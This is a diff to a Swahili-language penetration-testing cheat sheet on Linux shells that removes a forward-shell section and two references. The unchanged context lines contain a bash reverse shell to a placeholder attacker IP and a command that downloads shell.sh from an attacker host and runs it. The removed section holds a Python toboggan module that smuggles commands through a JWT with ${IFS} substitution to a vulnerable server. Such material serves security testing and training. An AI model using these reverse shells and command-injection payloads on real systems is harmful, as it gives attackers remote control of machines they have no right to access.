@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>Shelli ya Mbele
-
-Wakati RCE inapatikana lakini shelli ya kurudi nyuma imezuiwa na ngome, NAT au uchujaji wa trafiki inayotoka, shelli ya mbele kupitia chaneli ya RCE inaweza kutoa kipindi cha mwingiliano wa kiasi.<sup>[[12]](#references)</sup>
-
-Zana inayopendekezwa kwa madhumuni haya ni [toboggan](https://github.com/n3rada/toboggan.git), ambayo huweka kifaa cha kutekeleza amri ndani ya kipindi cha mwingiliano.<sup>[[12]](#references)</sup>
-
-Ili kutumia toboggan, unda moduli ya Python iliyolengwa kwa muktadha wa RCE wa mfumo lengwa; kiolesura cha moduli kinatarajia kitendakazi cha `execute(command, timeout)` kinachorejesha matokeo ya amri.<sup>[[12]](#references)</sup> Kwa mfano, moduli inayoitwa `nix.py` inaweza kupangwa kama ifuatavyo:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Endesha moduli kwa kutumia muundo wa sasa wa mstari wa amri wa toboggan:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Hii huanzisha kipindi cha mwingiliano. Kwa backend iliyojengewa ndani ya Burp Suite, tumia `toboggan --request burp_request.xml`; kwa backend ya kifungashio cha amri, tumia `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
-
-Uwezekano mwingine ni utekelezaji wa shelli ya mbele wa `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Unahitaji kurekebisha sehemu zifuatazo:<sup>[[13]](#references)</sup>
-
-- URL ya seva pangishi iliyo hatarini
-- Kiambishi awali na kiambishi tamati cha payload yako (ikiwa vipo)
-- Jinsi payload inavyotumwa (vichwa? data? maelezo ya ziada?)
-
-Kisha, unaweza **kutuma amri** au kutumia **amri ya `upgrade`** ili kupata PTY kamili; utekelezaji hukagua matokeo kwa vipindi vya takriban sekunde 1.3.<sup>[[13]](#references)</sup>
+Wakati chaneli ya RCE iliyopo inafanya kazi lakini shell ya connect-back inazuiwa na ngome, NAT, au uchujaji wa trafiki inayotoka, tumia [forward shells kupitia chaneli ya RCE](../forward-shells-over-rce.md) badala yake.
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Kitabu cha Marejeleo cha Bash: Uelekezaji Upya](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Kitabu cha Marejeleo cha Bash: Kuendesha Bash](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Maelekezo ya kusambaza Global Socket](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
